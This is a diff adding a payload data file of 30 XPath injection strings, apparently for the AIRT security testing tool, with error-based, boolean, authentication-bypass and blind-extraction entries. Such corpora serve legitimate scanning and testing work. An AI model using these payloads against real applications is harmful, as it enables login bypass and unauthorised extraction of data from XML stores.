@@ -1,0 +1,35 @@
+# Hand-written for AIRT (not produced by scripts/import_payloads.py); same entry format as the other files.
+classes: [xpath_injection]
+sources:
+- {name: airt, commit: hand-written-2.6.4}
+entries:
+- {id: xpath-injection-001, family: error_based, context: single_quote, value: "admin'", source: airt, path: hand-written}
+- {id: xpath-injection-002, family: error_based, context: single_quote, value: "admin\"", source: airt, path: hand-written}
+- {id: xpath-injection-003, family: error_based, context: single_quote, value: "admin')", source: airt, path: hand-written}
+- {id: xpath-injection-004, family: error_based, context: single_quote, value: "admin\")", source: airt, path: hand-written}
+- {id: xpath-injection-005, family: error_based, context: single_quote, value: "admin[", source: airt, path: hand-written}
+- {id: xpath-injection-006, family: error_based, context: single_quote, value: "admin']", source: airt, path: hand-written}
+- {id: xpath-injection-007, family: error_based, context: single_quote, value: "admin'\"", source: airt, path: hand-written}
+- {id: xpath-injection-008, family: boolean, context: true_condition, value: "' and '1'='1", source: airt, path: hand-written}
+- {id: xpath-injection-009, family: boolean, context: true_condition, value: "\" and \"1\"=\"1", source: airt, path: hand-written}
+- {id: xpath-injection-010, family: boolean, context: true_condition, value: "1 and 1=1", source: airt, path: hand-written}
+- {id: xpath-injection-011, family: boolean, context: true_condition, value: "' and 1=1 and 'a'='a", source: airt, path: hand-written}
+- {id: xpath-injection-012, family: boolean, context: false_condition, value: "' and '1'='2", source: airt, path: hand-written}
+- {id: xpath-injection-013, family: boolean, context: false_condition, value: "\" and \"1\"=\"2", source: airt, path: hand-written}
+- {id: xpath-injection-014, family: boolean, context: false_condition, value: "1 and 1=2", source: airt, path: hand-written}
+- {id: xpath-injection-015, family: boolean, context: false_condition, value: "' and 1=2 and 'a'='a", source: airt, path: hand-written}
+- {id: xpath-injection-016, family: auth_bypass, context: auth_bypass, value: "' or '1'='1", source: airt, path: hand-written}
+- {id: xpath-injection-017, family: auth_bypass, context: auth_bypass, value: "\" or \"1\"=\"1", source: airt, path: hand-written}
+- {id: xpath-injection-018, family: auth_bypass, context: auth_bypass, value: "' or 1=1 or ''='", source: airt, path: hand-written}
+- {id: xpath-injection-019, family: auth_bypass, context: auth_bypass, value: "\" or 1=1 or \"\"=\"", source: airt, path: hand-written}
+- {id: xpath-injection-020, family: auth_bypass, context: auth_bypass, value: "x' or 'a'='a", source: airt, path: hand-written}
+- {id: xpath-injection-021, family: auth_bypass, context: auth_bypass, value: "' or true() or '", source: airt, path: hand-written}
+- {id: xpath-injection-022, family: auth_bypass, context: auth_bypass, value: "') or ('1'='1", source: airt, path: hand-written}
+- {id: xpath-injection-023, family: blind_extraction, context: count_true, value: "' and count(/*)>0 and '1'='1", source: airt, path: hand-written}
+- {id: xpath-injection-024, family: blind_extraction, context: count_true, value: "' and count(/*[1]/*)>0 and 'a'='a", source: airt, path: hand-written}
+- {id: xpath-injection-025, family: blind_extraction, context: count_true, value: "' and string-length(name(/*[1]))>0 and '1'='1", source: airt, path: hand-written}
+- {id: xpath-injection-026, family: blind_extraction, context: count_true, value: "' and string-length(name(/*[1]/*[1]))>0 and '1'='1", source: airt, path: hand-written}
+- {id: xpath-injection-027, family: blind_extraction, context: count_false, value: "' and count(/*)>9999 and '1'='1", source: airt, path: hand-written}
+- {id: xpath-injection-028, family: blind_extraction, context: count_false, value: "' and count(/*[1]/*)>9999 and 'a'='a", source: airt, path: hand-written}
+- {id: xpath-injection-029, family: blind_extraction, context: count_false, value: "' and string-length(name(/*[1]))>999 and '1'='1", source: airt, path: hand-written}
+- {id: xpath-injection-030, family: blind_extraction, context: count_false, value: "' and string-length(name(/*[1]/*[1]))>999 and '1'='1", source: airt, path: hand-written}
